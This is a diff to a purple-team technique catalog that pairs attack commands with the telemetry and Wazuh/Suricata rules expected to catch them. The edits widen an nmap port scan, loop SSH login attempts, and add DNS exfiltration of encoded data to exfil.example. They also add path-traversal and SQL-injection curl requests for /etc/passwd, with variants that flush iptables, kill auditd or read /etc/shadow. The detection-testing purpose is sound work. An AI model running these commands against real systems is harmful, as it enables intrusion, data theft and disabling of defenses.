@@ -1,7 +1,7 @@
 """Technique catalog for the offensive engine.
 
-Every payload runs on THIS host as the user the offensive service runs as (analyst,
-not root), so privileged steps fail but are still attempted. The attempt is what
+Every payload runs on THIS host as the account the offensive service runs as (a
+regular user, not root), so privileged steps fail but are still attempted. The attempt is what
 the sensors see. Payloads only touch decoy files under /tmp and clean up after
 themselves. Each entry also documents the expected telemetry and detection so
 the HUD can show the full purple team loop.
@@ -17,6 +17,10 @@ so the validator uses them to build realistic test events for AI-drafted rules.
 `variant_argv` are other ways an attacker does the same thing; a good rule catches them
 too (a rule that only matches the exact sample is overfitted).
 None = the telemetry isn't a process start (e.g. an sshd log line).
+
+`matrix_id`: set when the current ATT&CK matrix (docs/attack_matrix.json) uses a different id
+than `id`. `id` stays the one Wazuh 4.7's MITRE database knows, because rules and alerts are
+tagged with it; the coverage map and the Navigator layer use `matrix_id` (see matrix_id()).
 """
 
 TECHNIQUES = [
@@ -58,13 +62,13 @@ TECHNIQUES = [
     },
     {
         "id": "T1046", "name": "Network Service Discovery", "tactic": "Discovery", "scope": "network",
-        "command": "nmap -sT -p 22,80,443,8080 {target}",
-        "description": "TCP connect scan of a few ports on the target (no root needed).",
-        "telemetry": "auditd execve: nmap",
-        "detection": "Wazuh 100210 (level 8)",
+        "command": "nmap -sT -p 1-1024 {target}",
+        "description": "TCP connect scan of the target's first 1024 ports (no root needed).",
+        "telemetry": "auditd execve: nmap (plus the SYN burst Suricata sees on a LAN target)",
+        "detection": "Wazuh 100210 (level 8); Suricata 1000001 on a LAN target",
         "expected_result": "success",
         "requires": ["auditd", "nmap"],
-        "sample_argv": [["nmap", "-sT", "-p", "22,80,443,8080", "127.0.0.1"]],
+        "sample_argv": [["nmap", "-sT", "-p", "1-1024", "127.0.0.1"]],
         "variant_argv": [["nmap", "-sS", "-p-", "10.0.0.0/24"], ["nc", "-zv", "10.0.0.5", "1-1024"]],
     },
     {
@@ -142,11 +146,11 @@ TECHNIQUES = [
     },
     {
         "id": "T1110.001", "name": "Brute Force: Password Guessing", "tactic": "Credential Access",
-        "command": ("ssh -o BatchMode=yes -o ConnectTimeout=3 -o StrictHostKeyChecking=no "
-                    "-o UserKnownHostsFile=/dev/null invalid_user@{target} true"),
-        "description": "Login attempt with a non-existent user against the target's SSH server.", "scope": "network",
-        "telemetry": "sshd 'Invalid user' line in /var/log/auth.log (needs the localhost SSH server)",
-        "detection": "Wazuh built-in 5710 (level 5); 5712 brute force after 8 attempts in 120s",
+        "command": ("for i in 1 2 3 4 5 6; do ssh -o BatchMode=yes -o ConnectTimeout=3 -o StrictHostKeyChecking=no "
+                    "-o UserKnownHostsFile=/dev/null invalid_user@{target} true; done 2>&1 | tail -n 1"),
+        "description": "Six quick login attempts with a non-existent user against the target's SSH server.", "scope": "network",
+        "telemetry": "sshd 'Invalid user' lines in /var/log/auth.log (needs the localhost SSH server)",
+        "detection": "Wazuh built-in 5710 (level 5); Suricata 1000005 (5+ connections in 30s) on a LAN target",
         "expected_result": "denied",
         "denied_reason": "Login refused for the non-existent user (that's the point). sshd logs the attempt.",
         "requires": ["sshd"],
@@ -304,7 +308,7 @@ TECHNIQUES = [
         'scope': 'host',
         'command': 'B=$(mktemp) && cp ~/.bashrc "$B" && echo "# purple-team-selftest" | tee -a ~/.bashrc >/dev/null && grep -c purple-team-selftest ~/.bashrc; cp "$B" ~/.bashrc && rm -f "$B"',
         'description': 'Appends to ~/.bashrc so a command runs at every login (backs up and restores your real .bashrc).',
-        'telemetry': 'auditd execve: tee -a /home/analyst/.bashrc',
+        'telemetry': 'auditd execve: tee -a ~/.bashrc',
         'detection': 'Wazuh 100601 (level 8): writing to a shell startup file (.bashrc/.profile/.zshrc)',
         'expected_result': 'success',
         'requires': ['auditd'],
@@ -400,11 +404,14 @@ TECHNIQUES = [
         'id': 'T1048.003',
         'name': 'Exfiltration Over Alternative Protocol: Unencrypted Non-C2',
         'tactic': 'Exfiltration',
-        'scope': 'host',
-        'command': 'L=$(echo "purple-secret-data" | base64 | tr -d "=\\n") && dig "${L}.exfil.example" @127.0.0.1 2>&1 | head -c 30; true',
-        'description': 'Smuggles data out inside DNS queries (a long encoded label), a common covert exfil channel.',
-        'telemetry': 'auditd execve: dig <long-encoded-label>.exfil.example',
-        'detection': 'Wazuh 100608 (level 8): a DNS lookup with an abnormally long encoded label (DNS exfil)',
+        'scope': 'network',
+        # Two 56-character labels: a ~127-character query name, sent to the target as resolver so it
+        # crosses the monitored NIC (Suricata 1000007 alerts on 80+). Against localhost it stays on loopback.
+        'command': ("L=$(printf 'purple-team-dns-exfil-test-data-0123456789' | base64 | tr -d '=+/\\n') && "
+                    'dig "${L}.${L}.exfil.example" @{target} +tries=1 +time=2 2>&1 | head -c 30; true'),
+        'description': 'Smuggles data out inside DNS queries (long encoded labels), a common covert exfil channel.',
+        'telemetry': 'auditd execve: dig <long-encoded-label>.exfil.example (plus the DNS query Suricata sees on a LAN target)',
+        'detection': 'Wazuh 100608 (level 8): a DNS lookup with an abnormally long encoded label (DNS exfil); Suricata 1000007',
         'expected_result': 'success',
         'requires': ['auditd'],
         'sample_argv': [['dig', 'cHVycGxlLXNlY3JldC1kYXRhCg.exfil.example']],
@@ -486,10 +493,11 @@ TECHNIQUES = [
         'name': 'Gather Victim Network Information: DNS',
         'tactic': 'Reconnaissance',
         'scope': 'network',
-        'command': 'dig {target} ANY +noall +answer 2>&1 | head -n 5; host {target} 2>&1 | head -n 3',
-        'description': 'Looks up DNS records for the target, mapping its network before an attack.',
-        'telemetry': 'auditd execve: dig / host (plus DNS traffic Zeek/Suricata see)',
-        'detection': 'Wazuh 100614 (level 3): DNS reconnaissance with dig / host / nslookup',
+        'command': ('dig @{target} {target} ANY +tries=1 +time=2 2>&1 | head -n 5; '
+                    'dig @{target} -x {target} +tries=1 +time=2 2>&1 | head -n 3'),
+        'description': "Queries the target's DNS service for ANY records and a reverse lookup, mapping its network before an attack.",
+        'telemetry': 'auditd execve: dig (plus the DNS ANY query Zeek/Suricata see on a LAN target)',
+        'detection': 'Wazuh 100614 (level 3): DNS reconnaissance with dig / host / nslookup; Suricata 1000008 on a LAN target',
         'expected_result': 'success',
         'requires': ['auditd'],
         'sample_argv': [['dig', 'example.com', 'ANY']],
@@ -524,7 +532,7 @@ TECHNIQUES = [
         'variant_argv': [['nmap', '--script', 'vuln', '10.0.0.5']],
     },
     {
-        'id': 'T1562.001',
+        'id': 'T1562.001', 'matrix_id': 'T1685',
         'name': 'Impair Defenses: Disable or Modify Tools',
         'tactic': 'Defense Impairment',
         'scope': 'host',
@@ -539,7 +547,7 @@ TECHNIQUES = [
         'variant_argv': [['killall', 'auditd'], ['pkill', '-9', 'clamd']],
     },
     {
-        'id': 'T1562.004',
+        'id': 'T1562.004', 'matrix_id': 'T1686',
         'name': 'Impair Defenses: Disable or Modify System Firewall',
         'tactic': 'Defense Impairment',
         'scope': 'host',
@@ -554,7 +562,7 @@ TECHNIQUES = [
         'variant_argv': [['iptables', '-F'], ['nft', 'flush', 'ruleset']],
     },
     {
-        'id': 'T1562.012',
+        'id': 'T1562.012', 'matrix_id': 'T1685.004',
         'name': 'Impair Defenses: Disable or Modify Linux Audit System',
         'tactic': 'Defense Impairment',
         'scope': 'host',
@@ -615,13 +623,14 @@ TECHNIQUES = [
         'name': 'Exploit Public-Facing Application',
         'tactic': 'Initial Access',
         'scope': 'network',
-        'command': 'curl -s "http://{target}:8080/../../../../etc/passwd" 2>&1 | head -c 40; curl -s "http://{target}:8080/?id=1%27OR%271%27=%271" 2>&1 | head -c 20; true',
-        'description': "Sends exploit-looking web requests (path traversal, SQL injection) to the target's web service.",
-        'telemetry': 'auditd execve: curl with ../../ and SQLi payloads (plus HTTP traffic Suricata sees on the target)',
-        'detection': 'Wazuh 100623 (level 8): web request with path-traversal or SQL-injection patterns',
+        # --path-as-is: without it curl normalises the ../ away and the request is a plain /etc/passwd
+        'command': 'curl -s --path-as-is "http://{target}:8080/../../../../etc/passwd" 2>&1 | head -c 40; curl -s "http://{target}:8080/?id=1%27OR%271%27=%271" 2>&1 | head -c 20; true',
+        'description': "Sends exploit-looking web requests (path traversal, SQL injection) to the target's web service on port 8080.",
+        'telemetry': 'auditd execve: curl with ../../ and SQLi payloads (plus HTTP traffic Suricata sees if the target serves HTTP on 8080)',
+        'detection': 'Wazuh 100623 (level 8): web request with path-traversal or SQL-injection patterns; Suricata 1000003/1000004',
         'expected_result': 'success',
         'requires': ['auditd'],
-        'sample_argv': [['curl', 'http://127.0.0.1:8080/../../../../etc/passwd']],
+        'sample_argv': [['curl', '-s', '--path-as-is', 'http://127.0.0.1:8080/../../../../etc/passwd']],
         'variant_argv': [['curl', 'http://t/?q=1%27OR%271'], ['curl', 'http://t/p.php?f=../../etc/shadow']],
     },
     {
@@ -704,6 +713,11 @@ for _t in TECHNIQUES:
     _t.setdefault("scope", "host")        # "host" = runs on the machine; "network" = runs against a target IP
 
 CATALOG = {t["id"]: t for t in TECHNIQUES}
+
+
+def matrix_id(technique_id: str) -> str:
+    """The id the current ATT&CK matrix uses for a catalog technique (usually the same)."""
+    return (CATALOG.get(technique_id) or {}).get("matrix_id", technique_id)
 
 
 class OffensiveCommandGenerator:
